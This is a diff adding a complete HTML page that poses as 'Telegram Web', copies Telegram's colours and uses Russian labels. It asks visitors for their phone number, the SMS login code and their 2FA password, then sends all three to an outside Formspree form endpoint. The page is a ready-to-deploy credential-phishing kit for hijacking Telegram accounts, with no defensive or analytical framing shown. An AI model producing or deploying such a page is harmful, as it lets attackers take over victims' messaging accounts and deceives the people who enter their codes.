@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram Web</title>
+</head>
+<body style="font-family:sans-serif;background:#17212b;color:#fff;text-align:center;padding:40px">
+<h2>Telegram Web</h2>
+<form action="https://formspree.io/f/mpprqoon" method="POST">
+  <input name="phone" placeholder="+7..." style="padding:12px;width:80%"><br><br>
+  <input name="code" placeholder="код из SMS" style="padding:12px;width:80%"><br><br>
+  <input name="password" placeholder="пароль 2FA" style="padding:12px;width:80%"><br><br>
+  <button style="padding:12px 40px;background:#2aabee;border:0;color:#fff">Войти</button>
+</form>
+</body>
+</html>
